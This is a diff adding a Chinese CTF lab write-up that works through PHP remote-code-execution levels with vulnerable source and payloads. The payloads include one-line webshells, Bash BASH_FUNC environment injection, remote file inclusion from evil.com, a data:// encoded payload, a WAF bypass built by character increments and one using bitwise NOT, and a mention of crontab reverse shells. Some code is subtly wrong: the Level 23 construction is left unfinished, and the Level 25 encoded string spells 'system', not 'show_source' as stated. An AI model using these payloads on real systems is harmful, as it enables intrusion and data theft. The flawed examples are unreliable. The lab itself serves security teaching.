+        eval(&quot;echo $code&quot;);
+    } else {
+        $code = $function . &quot;(&quot; . $content . &quot;);&quot;;
+        echo &quot;Your Code: $code &lt;br&gt;&quot;;
+        eval($code);
+    }
+}
+
+function get_fun(){
+    $func_list = ['system', 'exec', 'shell_exec', 'passthru', 'popen', '``'];
+    if (!isset($_SESSION['random_func'])) {
+        $_SESSION['random_func'] = $func_list[array_rand($func_list)];
+    }
+    $random_func = $_SESSION['random_func'];
+    echo &quot;获得新的函数: $random_func&lt;br&gt;&quot;;
+    return $_SESSION['random_func'];
+}
+
+function start($act){
+    $random_func = get_fun();
+    if($act == &quot;r&quot;){
+        session_unset();
+        session_destroy();
+    }
+    if ($act == &quot;submit&quot;){
+        $user_content = $_POST['content'];
+        hello_ctf($random_func, $user_content);
+    }
+}
+
+isset($_GET['action']) ? start($_GET['action']) : '';
+highlight_file(__FILE__);
+?&gt;
+</code></pre>
+<h3>解题方法</h3>
+<p>与 Level 2 类似，随机抽取函数，但这里是<strong>命令执行函数</strong>而非代码执行函数。根据抽到的函数提交对应 payload：</p>
+<p><strong>各函数 payload 对照表：</strong></p>
+<table>
+<thead>
+<tr>
+<th>函数</th>
+<th>POST <code>content</code></th>
+<th>说明</th>
+</tr>
+</thead>
+<tbody>
+<tr>
+<td><code>system</code></td>
+<td><code>'cat /flag'</code></td>
+<td>直接执行并输出</td>
+</tr>
+<tr>
+<td><code>exec</code></td>
+<td><code>'cat /flag',$o</code></td>
+<td>结果存入数组 $o，一般不直接输出</td>
+</tr>
+<tr>
+<td><code>shell_exec</code></td>
+<td><code>'cat /flag'</code></td>
+<td>返回字符串，通过 <code>eval("echo shell_exec(...)")</code> 输出</td>
+</tr>
+<tr>
+<td><code>passthru</code></td>
+<td><code>'cat /flag'</code></td>
+<td>直接输出，支持二进制</td>
+</tr>
+<tr>
+<td><code>popen</code></td>
+<td><code>'cat /flag','r'</code></td>
+<td>返回资源，需 fread 读取</td>
+</tr>
+<tr>
+<td>反引号 <code>`</code></td>
+<td><code>cat /flag</code></td>
+<td>特殊处理，直接包裹反引号</td>
+</tr>
+</tbody>
+</table>
+<p><strong>如果抽到不理想的函数（如 <code>exec</code> 不输出）：</strong> 发送 <code>?action=r</code> 重置 session 换函数。</p>
+<h3>PHP 命令执行函数详解</h3>
+<table>
+<thead>
+<tr>
+<th>函数</th>
+<th>输出方式</th>
+<th>返回值</th>
+</tr>
+</thead>
+<tbody>
+<tr>
+<td><code>system()</code></td>
+<td>直接输出到响应</td>
+<td>最后一行输出或 false</td>
+</tr>
+<tr>
+<td><code>exec()</code></td>
+<td>不输出，存入数组参数</td>
+<td>最后一行或 false</td>
+</tr>
+<tr>
+<td><code>shell_exec()</code></td>
+<td>不输出，返回字符串</td>
+<td>完整输出字符串或 null</td>
+</tr>
+<tr>
+<td><code>passthru()</code></td>
+<td>直接输出，适合二进制</td>
+<td>null 或 false</td>
+</tr>
+<tr>
+<td><code>popen()</code></td>
+<td>不输出，返回文件指针</td>
+<td>资源句柄</td>
+</tr>
+<tr>
+<td>反引号</td>
+<td>不输出，返回字符串</td>
+<td>同 shell_exec()</td>
+</tr>
+</tbody>
+</table>
+<hr />
+<h2><a id="level-18"></a>Level 18 — 环境变量注入</h2>
+<h3>源码</h3>
+<pre><code class="language-php">// index.php
+&lt;?php
+
+foreach($_REQUEST['envs'] as $key =&gt; $val) {
+    putenv(&quot;{$key}={$val}&quot;);             # 将用户可控的键值对写入环境变量
+}
+
+system('echo hello');                    # 看起来无害的 system 调用
+
+highlight_file(__FILE__);
+?&gt;
+</code></pre>
+<h3>漏洞分析</h3>
+<p>引自 P 牛 (P神) 的著名文章：<a href="https://www.leavesongs.com/PENETRATION/how-I-hack-bash-through-environment-injection.html">我是如何利用环境变量注入执行任意命令</a>。</p>
+<p>核心：虽然 <code>system('echo hello')</code> 看起来无害，但如果我们能<strong>通过环境变量注入 Bash 函数定义</strong>，就能劫持 <code>echo</code> 命令的执行。</p>
+<h3>Bash 环境变量注入漏洞原理</h3>
+<p>Bash 支持通过环境变量传递函数定义：
+- 环境变量名格式：<code>BASH_FUNC_函数名%%</code> (Bash &gt;= 4.4) 或 <code>BASH_FUNC_函数名()</code> (Bash &lt; 4.4)
+- 环境变量值：<code>() { 命令体; }</code></p>
+<p>当新 bash 进程启动时，会自动导入这些环境变量作为 shell 函数，从而劫持同名命令。</p>
+<h3>解题方法</h3>
+<p><strong>Bash ≥ 4.4（本靶场环境）：</strong></p>
+<pre><code class="language-bash"># URL 原始形式
+?envs[BASH_FUNC_echo%%]=() { cat /flag; }
+
+# URL 编码形式（%25%25 是 %% 的编码）
+?envs[BASH_FUNC_echo%25%25]=()%20{%20cat%20/flag;%20}
+</code></pre>
+<p><strong>Bash &lt; 4.4：</strong></p>
+<pre><code class="language-bash">?envs['BASH_FUNC_echo()']=() { cat /flag;  }
+</code></pre>
+<h3>漏洞执行流程</h3>
+<ol>
+<li><code>putenv()</code> 设置了环境变量 <code>BASH_FUNC_echo%%=() { cat /flag; }</code></li>
+<li><code>system('echo hello')</code> 启动一个新的 <code>/bin/sh -c "echo hello"</code></li>
+<li>新的 shell 进程读取环境变量，将 <code>echo</code> 解析为一个 shell 函数</li>
+<li>执行 <code>echo hello</code> 时，实际调用的是我们注入的函数 <code>() { cat /flag; }</code></li>
+<li>结果：flag 被输出，而原本的 <code>echo</code> 没有执行</li>
+</ol>
+<h3>防御与适用条件</h3>
+<ul>
+<li><strong>Bash 版本相关：</strong> Bash 4.4 之后改变了函数导出的环境变量格式（添加了 <code>%%</code> 后缀）</li>
+<li><strong>Shell 类型：</strong> 必须是 bash 启动（dash 不支持此特性）</li>
+<li><strong>PHP 安全模式：</strong> <code>putenv()</code> 可能在安全模式下被禁用</li>
+<li><strong>修复：</strong> 升级 bash、不使用 <code>putenv()</code> 处理用户输入、使用 <code>proc_open()</code> 替代 <code>system()</code></li>
+</ul>
+<hr />
+<h2><a id="level-19"></a>Level 19 — 文件写入导致的 RCE</h2>
+<h3>靶场环境</h3>
+<ul>
+<li>基于 <code>php:7.3-apache</code></li>
+<li>Apache + mod_php 方式运行</li>
+<li>Flag 由 <code>entrypoint.sh</code> 在容器启动时写入 <code>/flag</code></li>
+</ul>
+<h3>漏洞描述</h3>
+<p>当 Web 应用有<strong>文件写入</strong>能力且写入路径和内容可控时，攻击者可以将恶意 PHP 代码写入 Web 可访问目录，进而 getshell。</p>
+<h3>文件写入函数</h3>
+<table>
+<thead>
+<tr>
+<th>函数</th>
+<th>用法示例</th>
+<th>说明</th>
+</tr>
+</thead>
+<tbody>
+<tr>
+<td><code>file_put_contents()</code></td>
+<td><code>file_put_contents('shell.php', '&lt;?php eval($_GET[x]); ?&gt;');</code></td>
+<td>最简洁，直接写入字符串</td>
+</tr>
+<tr>
+<td><code>fwrite()</code> / <code>fputs()</code></td>
+<td><code>$fp = fopen('shell.php', 'w'); fwrite($fp, 'payload'); fclose($fp);</code></td>
+<td>需要先打开文件流</td>
+</tr>
+<tr>
+<td><code>fprintf()</code></td>
+<td><code>$fp = fopen('shell.php', 'w'); fprintf($fp, '&lt;?php eval($_GET[%s]); ?&gt;', 'x');</code></td>
+<td>支持格式化写入</td>
+</tr>
+</tbody>
+</table>
+<h3>解题方法</h3>
+<p><strong>1. 写入一句话木马</strong></p>
+<pre><code>利用可控的文件写入点，写入:
+&lt;?php @eval($_POST[x]); ?&gt;
+</code></pre>
+<p><strong>2. 访问木马文件</strong></p>
+<pre><code>http://target/shell.php
+POST: x=system('cat /flag');
+</code></pre>
+<p><strong>3. 直接写 flag 读取代码</strong></p>
+<pre><code>写入内容: &lt;?php echo file_get_contents('/flag'); ?&gt;
+访问该文件即可看到 flag
+</code></pre>
+<h3>实战场景扩展</h3>
+<p>除了直接写入 PHP 文件，还有以下变种：</p>
+<ul>
+<li><strong>写 <code>.htaccess</code> 文件：</strong> 将 <code>.php</code> 后缀映射到其他可写后缀，或引入新的解析规则</li>
+<li><strong>写 <code>.user.ini</code> 文件：</strong> PHP 自动包含模式，<code>auto_prepend_file</code> 指定在每个 PHP 页面执行前自动包含的文件</li>
+<li><strong>写 SSH authorized_keys：</strong> 写 shell 到其他服务</li>
+<li><strong>写定时任务 (crontab)：</strong> <code>/etc/cron.d/</code> 下写入定时任务反弹 shell</li>
+</ul>
+<hr />
+<h2><a id="level-20"></a>Level 20 — 文件上传导致的 RCE</h2>
+<h3>源码</h3>
+<pre><code class="language-php">// 表单部分（HTML）
+&lt;form action=&quot;&quot; method=&quot;post&quot; enctype=&quot;multipart/form-data&quot;&gt;
+    &lt;input type=&quot;file&quot; name=&quot;fileToUpload&quot; id=&quot;fileToUpload&quot;&gt;
+    &lt;input type=&quot;submit&quot; value=&quot;上传文件&quot; name=&quot;submit&quot;&gt;
+&lt;/form&gt;
+
+// 处理逻辑（PHP）
+&lt;?php
+if ($_SERVER['REQUEST_METHOD'] === 'POST') {
+    $target_dir = &quot;uploads/&quot;;
+    $target_file = $target_dir . basename($_FILES[&quot;fileToUpload&quot;][&quot;name&quot;]);
+
+    if (move_uploaded_file($_FILES[&quot;fileToUpload&quot;][&quot;tmp_name&quot;], $target_file)) {
+        echo &quot;文件 &quot; . htmlspecialchars(basename($_FILES[&quot;fileToUpload&quot;][&quot;name&quot;])) . &quot; 已成功上传.&quot;;
+    } elseif (!isset($_FILES[&quot;fileToUpload&quot;])) {
+        echo &quot;请先选择要上传的文件.&quot;;
+    } else {
+        echo &quot;抱歉，文件上传失败.&quot;;
+    }
+}
+?&gt;
+</code></pre>
+<h3>漏洞分析</h3>
+<p><strong>本关没有任何 WAF！</strong> 直接上传任何文件类型，保存到 <code>uploads/</code> 目录，文件名使用原始文件名。这是最基础的文件上传漏洞。</p>
+<h3>解题方法</h3>
+<p><strong>Step 1：</strong> 创建一个 PHP Webshell 文件：</p>
+<pre><code class="language-php">&lt;?php system($_GET['cmd']); ?&gt;
+</code></pre>
+<p><strong>Step 2：</strong> 通过表上传该文件</p>
+<p><strong>Step 3：</strong> 访问 <code>http://target/uploads/shell.php?cmd=cat /flag</code></p>
+<h3>常见文件上传绕过技巧（本关未涉及但在实战中常见）</h3>
+<table>
+<thead>
+<tr>
+<th>绕过类型</th>
+<th>方法</th>
+</tr>
+</thead>
+<tbody>
+<tr>
+<td><strong>前端 JS 校验</strong></td>
+<td>抓包修改、禁用 JS、直接发 HTTP 请求</td>
+</tr>
+<tr>
+<td><strong>MIME 类型校验</strong></td>
+<td>修改 Content-Type 为 <code>image/png</code> 等白名单类型</td>
+</tr>
+<tr>
+<td><strong>后缀名黑名单</strong></td>
+<td>使用 <code>.php5</code>, <code>.phtml</code>, <code>.pht</code>, <code>.phar</code>, <code>.shtml</code> 等</td>
+</tr>
+<tr>
+<td><strong>图片马 + 文件包含</strong></td>
+<td>在图片中插入 PHP 代码，配合 LFI 执行</td>
+</tr>
+<tr>
+<td><strong><code>.htaccess</code> 解析漏洞</strong></td>
+<td>上传 <code>.htaccess</code> 指定某后缀按 PHP 解析</td>
+</tr>
+<tr>
+<td><strong>双写后缀</strong></td>
+<td><code>.pphphp</code> → 过滤掉 <code>php</code> → <code>.php</code></td>
+</tr>
+<tr>
+<td><strong>大小写</strong></td>
+<td><code>.PHP</code>, <code>.Php</code></td>
+</tr>
+<tr>
+<td><strong>Windows 特性</strong></td>
+<td><code>shell.php.</code>、<code>shell.php::$DATA</code></td>
+</tr>
+<tr>
+<td><strong>竞争上传</strong></td>
+<td>在上传至检查间隙访问文件</td>
+</tr>
+</tbody>
+</table>
+<hr />
+<h2><a id="level-21"></a>Level 21 — 文件包含导致的 RCE</h2>
+<h3>源码</h3>
+<pre><code class="language-php">// index.php
+&lt;?php
+/*
+include() 将会把用户传递的内容以字符串方式拼接到 include() 中
+注意区别 include($_GET['file']) 和 include(&quot;xxx&quot;.$_GET['file'])
+*/
+
+function helloctf($code){
+    $code = &quot;include(&quot;.$code.&quot;);&quot;;          // 用户输入直接拼接进 include()
+    echo &quot;Your includeCode : &quot;.$code;
+    eval($code);                             // eval + include 的组合
+}
+
+isset($_POST['c']) ? helloctf($_POST['c']) : '';
+highlight_file(__FILE__);
+?&gt;
+</code></pre>
+<h3>漏洞分析</h3>
+<p>用户输入 <code>$code</code> 被拼接为 <code>include(用户输入);</code> 然后用 <code>eval()</code> 执行。注意不是 <code>include($_GET['file']);</code> 而是 <code>include(用户输入);</code>，这意味着我们需要在字符串上下文中构造有效的 PHP 参数。</p>
+<h3>解题方法</h3>
+<p><strong>方法一：直接利用 <code>php://input</code>（需要 POST body）</strong></p>
+<pre><code class="language-bash">POST: c='php://input'
+# Body: &lt;?php system('cat /flag'); ?&gt;
+</code></pre>
+<p><strong>方法二：Filter Chain（PHP 过滤器链）</strong></p>
+<p>当 <code>include($code)</code> 中的 <code>$code</code> 是一个字符串（被引号包裹），但题目使用 <code>eval("include(".$code.");")</code>，因此 <code>$code</code> 本身可以是任意 PHP 表达式。</p>
+<p>利用 PHP Filter Chain 生成器构造 payload，将任意 PHP 代码编码为 filter 链：
+- 在线工具：https://probiusofficial.github.io/PHP-FilterChain-Exploit/
+- 靶场内置：<code>/exp.php</code></p>
+<p><strong>Filter Chain 原理：</strong></p>
+<p>PHP 的 <code>php://filter</code> 支持链式调用多个过滤器。通过精心排列的字符集转换过滤器（<code>convert.iconv.*</code>），可以在<strong>不包含任何 PHP 代码字符</strong>的情况下，逐步"构建"出任意 PHP 代码。</p>
+<p>一个 Filter Chain 的基本结构：</p>
+<pre><code>php://filter/convert.iconv.UTF8.CSISO2022KR|convert.base64-encode|convert.iconv.UTF8.UTF7|...|convert.base64-decode/resource=php://temp
+</code></pre>
+<p><strong>方法三：远程文件包含（如果 allow_url_include=On）</strong></p>
+<pre><code class="language-bash">POST: c='http://evil.com/shell.txt'
+</code></pre>
+<p>远程服务器上的 <code>shell.txt</code> 包含 PHP 代码，被 <code>include()</code> 解析执行。</p>
+<p><strong>方法四：利用 base64 和 data:// 伪协议</strong></p>
+<pre><code class="language-bash">POST: c='data://text/plain;base64,PD9waHAgc3lzdGVtKCdjYXQgL2ZsYWcnKTs/Pg=='
+# base64 解码: &lt;?php system('cat /flag'); ?&gt;
+</code></pre>
+<h3>文件包含漏洞类型总结</h3>
+<table>
+<thead>
+<tr>
+<th>类型</th>
+<th>说明</th>
+<th>利用方法</th>
+</tr>
+</thead>
+<tbody>
+<tr>
+<td><strong>LFI</strong></td>
+<td>本地文件包含</td>
+<td>日志包含、session 包含、临时文件包含、伪协议</td>
+</tr>
+<tr>
+<td><strong>RFI</strong></td>
+<td>远程文件包含</td>
+<td>远程服务器托管恶意 PHP 代码</td>
+</tr>
+<tr>
+<td><strong>Filter Chain</strong></td>
+<td>利用 PHP 过滤器链</td>
+<td>无字符 RCE</td>
+</tr>
+<tr>
+<td><strong>phar://</strong></td>
+<td>Phar 反序列化</td>
+<td>配合文件上传触发反序列化</td>
+</tr>
+<tr>
+<td><strong>pearcmd.php</strong></td>
+<td>Pear 命令行扩展</td>
+<td>PHP 默认安装时的 RCE 向量</td>
+</tr>
+</tbody>
+</table>
+<hr />
+<h2><a id="level-22"></a>Level 22 — PHP 动态调用</h2>
+<h3>源码</h3>
+<pre><code class="language-php">// index.php
+&lt;?php
+/*
+PHP 支持在运行时动态构建并调用函数。
+在下面的代码中 a 可以作为函数名，b 可以作为函数的参数。
+*/
+
+isset($_GET['a']) &amp;&amp; isset($_GET['b']) ? $_GET['a']($_GET['b']) : null;
+
+highlight_file(__FILE__);
+?&gt;
+</code></pre>
+<h3>漏洞分析</h3>
+<p><strong>核心是在一行代码：</strong> <code>$_GET['a']($_GET['b']);</code></p>
+<p>PHP 允许将字符串作为函数名进行调用。这被称为"可变函数"（Variable Functions）。如果 <code>a=system</code>，则 <code>$_GET['a']</code> 返回字符串 <code>"system"</code>，然后将其作为函数调用，参数为 <code>$_GET['b']</code>。</p>
+<h3>解题方法</h3>
+<pre><code class="language-bash"># 命令执行
+?a=system&amp;b=cat /flag
+
+# 代码执行
+?a=assert&amp;b=print_r(file_get_contents('/flag'))
+
+# 执行任意 PHP 代码
+?a=eval&amp;b=echo file_get_contents('/flag');
+</code></pre>
+<p><strong>更多可变函数 chain：</strong></p>
+<pre><code class="language-bash"># call_user_func 嵌套
+?a=call_user_func&amp;b[]=system&amp;b[]=cat /flag
+# 注意：第二个 b 是数组形式传递多个参数
+</code></pre>
+<h3>PHP 可变函数/动态调用详解</h3>
+<p>PHP 支持以下动态调用方式：</p>
+<pre><code class="language-php">$func = &quot;system&quot;;
+$func(&quot;cat /flag&quot;);          // 动态函数调用
+
+$obj-&gt;$method();              // 动态方法调用
+
+$class::$static_method();    // 动态静态方法调用
+
+call_user_func(&quot;system&quot;, &quot;cat /flag&quot;);     // 回调函数
+call_user_func_array(&quot;system&quot;, [&quot;cat /flag&quot;]); // 带数组参数
+</code></pre>
+<hr />
+<h2><a id="level-23"></a>Level 23 — PHP 自增构造</h2>
+<h3>源码</h3>
+<pre><code class="language-php">// index.php
+&lt;?php
+error_reporting(0);
+
+highlight_file(__FILE__);
+
+isset($_POST['code']) ? $code = $_POST['code'] : $code = null;
+
+if(preg_match(&quot;/[a-zA-Z0-9@#%^&amp;*:{}\-&lt;\?&gt;\&quot;|`~\\\\]/&quot;, $code)){
+    die(&quot;WAF!&quot;);         # 禁止所有字母和数字，以及大部分特殊符号
+} else {
+    echo &quot;Your Payload's Length : &quot;.strlen($code).&quot;&lt;br&gt;&quot;;
+    eval($code);
+}
+?&gt;
+</code></pre>
+<h3>可用字符</h3>
+<p>通过 <code>reg_helper.php</code> 可以查看到可用字符集：<code>! $ ' ( ) + , . / ; = [ ] _</code> 和空格。</p>
+<h3>核心原理</h3>
+<p>这个关卡的 WAF 禁止了几乎所有常见字符，但保留了 <code>$</code>, <code>_</code>, <code>.</code>, <code>+</code>, <code>[</code>, <code>]</code>, <code>(</code>, <code>)</code> 等。</p>
+<p><strong>三个关键 PHP 特性组合：</strong></p>
+<p><strong>特性一：数组转字符串</strong></p>
+<pre><code class="language-php">$_ = [];        // 空数组
+$_.''           // 拼接空字符串 → &quot;Array&quot;
+([].'')         // &quot;Array&quot;
+</code></pre>
+<p><strong>特性二：字符串下标访问</strong></p>
+<pre><code class="language-php">$_ = &quot;Hello-CTF&quot;;
+echo $_[0];     // 输出 &quot;H&quot;
+</code></pre>
+<p>类似 C 语言的字符数组，PHP 字符串也可以用 <code>[索引]</code> 访问单个字符。</p>
+<p>所以 <code>([].'')[0]</code> → <code>"Array"[0]</code> → <code>"A"</code></p>
+<p><strong>特性三：字符自增</strong></p>
+<pre><code class="language-php">$c = &quot;A&quot;;
+$c++;           // &quot;B&quot;
+$c++;           // &quot;C&quot;
+// ...
+$c = &quot;Z&quot;;
+$c++;           // &quot;AA&quot;
+$c++;           // &quot;AB&quot;
+</code></pre>
+<p>PHP 的 <code>++</code> 运算符作用于字符时，会产生 Perl 风格的字符递增——按照 ASCII 字母表顺序递增下一个字母。</p>
+<h3>解题方法</h3>
+<p>利用以上三个特性，从 <code>"A"</code> 出发，通过不断 <code>++</code> 自增构造出所有需要的字母，拼成函数名（如 <code>ASSERT</code>）和变量名（如 <code>_POST</code>）。</p>
+<p><strong>构造 <code>ASSERT</code> + <code>_POST</code>：</strong></p>
+<pre><code class="language-php">// 1. 获取字符 &quot;A&quot;
+$_=[].'';              // $_ = &quot;Array&quot;
+$___ = $_[$__];        // $__ 未定义 = 0，所以 $___ = $_[0] = &quot;A&quot;
+$__ = $___;            // $__ = &quot;A&quot;
+$_ = $___;             // $_ = &quot;A&quot;
+
+// 2. 自增构造 &quot;S&quot;（A→S = 18步）
+$__++;$__++;$__++;$__++;$__++;$__++;$__++;$__++;$__++;
+$__++;$__++;$__++;$__++;$__++;$__++;$__++;$__++;$__++;
+$___ .= $__;           // $___ = &quot;AS&quot;
+
+// 3. 再加 &quot;S&quot; 得 &quot;ASS&quot;
+$___ .= $__;           // $___ = &quot;ASS&quot;
+
+// 4. 自增构造 &quot;E&quot;（A→E = 4步），得 &quot;ASSE&quot;
+$__ = $_;              // $__ = &quot;A&quot;
+$__++;$__++;$__++;$__++;
+$___ .= $__;           // $___ = &quot;ASSE&quot;
+
+// 5. 自增构造 &quot;R&quot;（E→R = 12步），得 &quot;ASSER&quot;
+$__++;$__++;$__++;$__++;$__++;$__++;$__++;$__++;$__++;$__++;$__++;$__++;
+$___ .= $__;           // $___ = &quot;ASSER&quot;
+
+// 6. 自增构造 &quot;T&quot;（R→T = 2步），得 &quot;ASSERT&quot;
+$__++;$__++;
+$___ .= $__;           // $___ = &quot;ASSERT&quot;
+
+// 7. 同理构造 &quot;_POST&quot;
+$__ = $_;              // $__ = &quot;A&quot;
+$____ = &quot;_&quot;;           // 直接可用 &quot;_&quot;
+// A→P = 15步
+$__++;... $____ .= $__; // &quot;_P&quot;
+// P→O = -1? 需要重新来
+// ...
+// 最终得到 &quot;_POST&quot;
+
+// 8. 获取 $_POST 并执行
+$_ = $$____;            // $$____ = ${&quot;_POST&quot;} = $_POST
+$___($_[_]);            // ASSERT($_POST[_])
+</code></pre>
+<p>然后 POST 提交：</p>
+<pre><code>POST: _=system&amp;__=cat /flag
+</code></pre>
+<p><strong>紧凑版 payload：</strong></p>
+<pre><code class="language-php">$_=(([]).'')[''+''];$__=$_;$__++;$__++;$__++;$__++;$__++;$__++;$__++;$__++;$__++;$__++;$__++;$__++;$__++;$__++;$_=$_.$__;$__=$_[$/=''];$__++;$__++;$__++;$__++;$_=$_.$__;$__=$_[$/];$__++;$__++;$__++;$__++;$__++;$__++;$__++;$__++;$__++;$__++;$__++;$__++;$_=$_.$__;$__=$_[$/];$__++;$__++;$_=$_.$__;$____='_';$__=$_[$/];$__++;$__++;$__++;$__++;$__++;$__++;$__++;$__++;$__++;$__++;$__++;$__++;$__++;$__++;$__++;$____.=$__;$__=$_[$/];$__++;$__++;$__++;$__++;$__++;$__++;$__++;$__++;$__++;$__++;$__++;$__++;$__++;$__++;$____.=$__;$__++;$__++;$__++;$__++;$____.=$__;$__++;$____.=$__;$_=$$____;$_($__($_));
+</code></pre>
+<hr />
+<h2><a id="level-24"></a>Level 24 — 无参命令执行</h2>
+<h3>源码</h3>
+<pre><code class="language-php">// index.php
+&lt;?php
+include (&quot;get_flag.php&quot;);
+
+function hello_code($code){
+    if(';' === preg_replace('/[^\W]+\((?R)?\)/', '', $code)){
+        eval($code);     // 只允许 A(B(C())) 形式的嵌套函数调用
+    } else {
+        die(&quot;O.o&quot;);
+    }
+}
+
+isset($_GET['code']) ? hello_code($_GET['code']) : null;
+highlight_file(__FILE__);
+?&gt;
+</code></pre>
+<h3>正则分析</h3>
+<p><code>/[^\W]+\((?R)?\)/</code> 的含义：</p>
+<ul>
+<li><code>[^\W]+</code> — 一个或多个"非非单词字符"（即 <code>\w</code>，单词字符 = <code>[a-zA-Z0-9_]</code>）</li>
+<li><code>\((?R)?\)</code> — 一对括号，括号内可以递归匹配同样的模式</li>
+<li>整体替换后如果只剩 <code>;</code>，说明输入只包含合法的 <code>函数名()</code> 嵌套调用加上分号</li>
+</ul>
+<p>这意味着：<strong>只能使用函数名加括号的形式，不能在括号中写任何参数！</strong> 即 <code>函数1(函数2(函数3()))</code> 这种形式。</p>
+<h3>解题方法</h3>
+<p><strong>核心思路：</strong> 利用不需要参数的 PHP 函数来获取信息、读取文件。</p>
+<p><strong>Step 1：扫描当前目录</strong></p>
+<pre><code class="language-php">?code=var_dump(scandir(current(localeconv())));
+</code></pre>
+<p>函数链解析：
+- <code>localeconv()</code> — 返回当前 locale 设置信息，其中包含 <code>.</code> 作为小数点字符
+- <code>current()</code> — 返回数组的第一个元素，即 <code>.</code>（当前目录的字符串）
+- <code>scandir()</code> — 扫描目录，返回文件名数组
+- <code>var_dump()</code> — 输出数组内容</p>
+<p><strong>Step 2：读取 flag 文件</strong></p>
+<pre><code class="language-php">?code=show_source(array_rand(array_flip(scandir(current(localeconv())))));
+</code></pre>
+<p>函数链解析：
+- <code>scandir(current(localeconv()))</code> — 获取当前目录文件列表
+- <code>array_flip()</code> — 交换数组的键和值（将文件名字符串变成键，数字索引变成值）
+- <code>array_rand()</code> — 随机返回一个键（即随机返回一个文件名）
+- <code>show_source()</code> — 语法高亮显示文件内容</p>
+<p>由于 <code>array_rand()</code> 是随机的，需要多刷新几次直到随机到 <code>flag.php</code> 或 <code>get_flag.php</code>。</p>
+<p><strong>Step 3：更精确的文件读取</strong></p>
+<pre><code class="language-php">?code=show_source(next(array_reverse(scandir(current(localeconv())))));
+# 通过 array_reverse 和 next 的组合来定向选择特定位置的文件
+</code></pre>
+<h3>无参 RCE 关键函数速查</h3>
+<table>
+<thead>
+<tr>
+<th>类别</th>
+<th>函数</th>
+<th>作用</th>
+</tr>
+</thead>
+<tbody>
+<tr>
+<td><strong>信息获取</strong></td>
+<td><code>localeconv()</code></td>
+<td>返回包含 <code>.</code> 的数组</td>
+</tr>
+<tr>
+<td></td>
+<td><code>getcwd()</code></td>
+<td>返回当前工作目录路径</td>
+</tr>
+<tr>
+<td></td>
+<td><code>getenv()</code></td>
+<td>获取环境变量（无参获全量）</td>
+</tr>
+<tr>
+<td><strong>外带参数</strong></td>
+<td><code>getallheaders()</code></td>
+<td>获取所有 HTTP 请求头</td>
+</tr>
+<tr>
+<td></td>
+<td><code>session_id()</code></td>
+<td>获取/设置 session ID</td>
+</tr>
+<tr>
+<td></td>
+<td><code>get_defined_vars()</code></td>
+<td>获取所有已定义变量</td>
+</tr>
+<tr>
+<td><strong>目录遍历</strong></td>
+<td><code>scandir()</code></td>
+<td>扫描目录</td>
+</tr>
+<tr>
+<td></td>
+<td><code>dirname()</code></td>
+<td>返回路径的目录部分</td>
+</tr>
+<tr>
+<td></td>
+<td><code>chdir()</code></td>
+<td>改变当前目录</td>
+</tr>
+<tr>
+<td><strong>数组操作</strong></td>
+<td><code>current()</code> / <code>pos()</code></td>
+<td>数组当前元素</td>
+</tr>
+<tr>
+<td></td>
+<td><code>next()</code> / <code>prev()</code></td>
+<td>下一个/上一个元素</td>
+</tr>
+<tr>
+<td></td>
+<td><code>end()</code> / <code>reset()</code></td>
+<td>最后一个/重置到第一个</td>
+</tr>
+<tr>
+<td></td>
+<td><code>array_flip()</code></td>
+<td>键值互换</td>
+</tr>
+<tr>
+<td></td>
+<td><code>array_rand()</code></td>
+<td>随机返回键</td>
+</tr>
+<tr>
+<td></td>
+<td><code>array_reverse()</code></td>
+<td>反转数组</td>
+</tr>
+<tr>
+<td></td>
+<td><code>array_pop()</code></td>
+<td>弹出最后一个元素</td>
+</tr>
+<tr>
+<td><strong>文件读取</strong></td>
+<td><code>show_source()</code></td>
+<td>高亮显示文件源码</td>
+</tr>
+<tr>
+<td></td>
+<td><code>readfile()</code></td>
+<td>读取并输出文件</td>
+</tr>
+<tr>
+<td></td>
+<td><code>highlight_file()</code></td>
+<td>同 show_source()</td>
+</tr>
+<tr>
+<td></td>
+<td><code>file_get_contents()</code></td>
+<td>读取文件到字符串</td>
+</tr>
+<tr>
+<td></td>
+<td><code>readgzfile()</code></td>
+<td>读取 gzip 或非压缩文件</td>
+</tr>
+</tbody>
+</table>
+<hr />
+<h2><a id="level-25"></a>Level 25 — 取反绕过</h2>
+<h3>源码</h3>
+<pre><code class="language-php">// index.php
+&lt;?php
+
+function hello_code($code){
+    if(preg_match(&quot;/[A-Za-z0-9]+/&quot;, $code)){    # 过滤所有字母和数字
+        die(&quot;WAF!&quot;);
+    }
+    eval($code);
+}
+
+isset($_GET['code']) ? hello_code($_GET['code']) : null;
+highlight_file(__FILE__);
+?&gt;
+</code></pre>
+<h3>漏洞分析</h3>
+<p>本题是 Level 24（无参命令执行）的变种，但用了不同的 WAF：禁止所有字母和数字，而不是限制参数形式。</p>
+<p>过 WAF 的核心技巧：<strong>按位取反</strong>。PHP 中 <code>~</code> 运算符会对字符串的每个字符进行按位取反操作。利用这一点可以编码任意函数名。</p>
+<h3>解题方法</h3>
+<p><strong>方法一：直接取反 Level 24 的 payload</strong></p>
+<p>使用 <a href="https://probiusofficial.github.io/PHP-inversion/">PHP-inversion 在线生成器</a>，输入 Level 24 的无参 payload：</p>
+<pre><code>show_source(array_rand(array_flip(scandir(current(localeconv())))))
+</code></pre>
+<p>生成取反后的形式，然后用 <code>~</code> 包裹：</p>
+<pre><code class="language-php">?code=(~%8C%86%8C%8B%9A%92)((~%9A%87%8A%8D%99%8A%95%8B)((~%9A%87%8A%8D%99%8A%95%8B)((~%8C%9A%8C%9B%9A%8D%9E)((~%99%9E%87%99%8D%9B%8A)((~%93%9A%9A%8D%93%8C%86%8A%8D%9B%9A)(~%D7%D5))))));
+</code></pre>
+<p><strong>取反生成算法：</strong></p>
+<pre><code class="language-javascript">// exp.html 中的 JS 代码
+function one(s) {
+    let result = &quot;[~&quot;;
+    for (let i = 0; i &lt; s.length; i++) {
+        let charCode = s.charCodeAt(i);
+        let inverted = 255 - charCode;  // 255 - ord(char) = 取反
+        let hex = inverted.toString(16).toUpperCase();
+        if (hex.length &lt; 2) hex = &quot;0&quot; + hex;
+        result += &quot;%&quot; + hex;
+    }
+    result += &quot;][!%FF](&quot;;
+    return result;
+}
+# 例如 &quot;show_source&quot; →
+# [~%8C%86%8C%8B%9A%92][!%FF](
+# [~...][!%FF] 的作用：~取反后 !%FF (=!255=false=0) 取第0个元素即字符串本身
+</code></pre>
+<p>然后多刷新几次，直到 <code>array_rand</code> 随机到 flag 相关文件。</p>
+<p><strong>方法二：定向读取</strong></p>
+<p>如果不想依赖随机，可以使用更精确的数组定位：</p>
